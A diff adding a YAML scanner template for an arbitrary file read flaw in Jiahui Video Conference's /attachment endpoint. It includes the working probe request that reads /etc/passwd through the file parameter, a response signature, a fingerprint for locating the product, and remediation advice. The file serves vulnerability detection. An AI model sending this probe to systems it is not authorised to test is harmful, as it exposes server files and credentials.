@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0114
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /attachment?file=/etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 佳会视频会议attachment任意文件读取
+    Description: |-
+      佳会视频会议是由杭州叁体网络科技有限公司开发的一款线上视频会议软件，叁体·佳会3.0是业内首家兼容HTML5/WebRTC技术的网络会议产品,无需下载任何客户端与插件，即可开启视频会议，无需下载插件即可分享屏幕,甚至只需要用微信/QQ扫描二维码，就能加入视频会议。
+
+      佳会视频会议/attachment接口存在任意文件读取漏洞，攻击者可以利用漏洞读取服务器上的任意文件，包括配置文件等敏感信息。
+      响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：body="/user/get_app_scheme?site_id="
+  en:
+    Name: Jiahui Video Conference attachment Arbitrary File Read
+    Description: |-
+      Jiahui Video Conference is an online video conferencing software developed by Hangzhou Santi Network Technology Co., Ltd. Santi Jiahui 3.0 is the industry's first web conferencing product compatible with HTML5/WebRTC technology; it can start video conferences without downloading any client or plugin, share the screen without downloading a plugin, and even join a video conference simply by scanning a QR code with WeChat/QQ.
+
+      The Jiahui Video Conference /attachment interface has an arbitrary file read vulnerability, which an attacker can exploit to read arbitrary files on the server, including sensitive information such as configuration files.
+      The response body contains `root:x:0:0` (first line of Linux /etc/passwd) — the file content was read out, which is hard evidence.
+      Read-only, no writes, no side effects; no match when the target normalizes the path or a WAF blocks it; if the requested filename does not match the signature (e.g., a different file was actually read), please supplement Content according to the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: body="/user/get_app_scheme?site_id="'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
